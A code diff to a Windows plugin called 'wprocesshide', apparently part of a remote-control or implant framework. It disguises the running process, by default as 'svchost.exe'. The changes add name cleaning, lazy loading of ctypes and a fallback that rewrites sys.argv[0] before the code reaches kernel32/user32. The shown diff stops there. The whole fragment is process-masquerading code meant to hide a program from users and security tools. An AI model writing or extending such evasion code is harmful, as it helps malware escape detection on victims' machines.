@@ -1,4 +1,3 @@
-import ctypes
 import os
 import sys
 
@@ -12,14 +11,41 @@ PLUGIN = {
 }
 
 
+def _clean_name(value):
+    text = str(value or "").strip()
+    if len(text) >= 2 and text[0] == text[-1] and text[0] in ("'", '"', "`"):
+        text = text[1:-1].strip()
+    return text
+
+
+def _load_ctypes():
+    try:
+        import ctypes
+        if not hasattr(ctypes, "CDLL") or not hasattr(ctypes, "windll"):
+            return None
+        return ctypes
+    except Exception:
+        return None
+
+
 def run(runtime, args):
     if os.name != "nt":
         return {"ok": False, "error": "wprocesshide is Windows-only"}
-    requested = str((args or {}).get("new_name") or (args or {}).get("name") or "").strip()
+    requested = _clean_name((args or {}).get("new_name") or (args or {}).get("name") or "")
     name = requested or "svchost.exe"
     methods = []
     error = ""
     try:
+        ctypes = _load_ctypes()
+        if ctypes is None:
+            try:
+                sys.argv[0] = name
+                methods.append("python_argv0")
+            except Exception:
+                pass
+            result = {"ok": False, "requested": name, "applied": name, "methods": methods, "error": "Windows identity APIs unavailable: ctypes.CDLL/windll missing"}
+            runtime.emit(f"Windows process identity limited: {name}")
+            return result
         kernel32 = ctypes.windll.kernel32
         user32 = ctypes.windll.user32
         from ctypes import wintypes
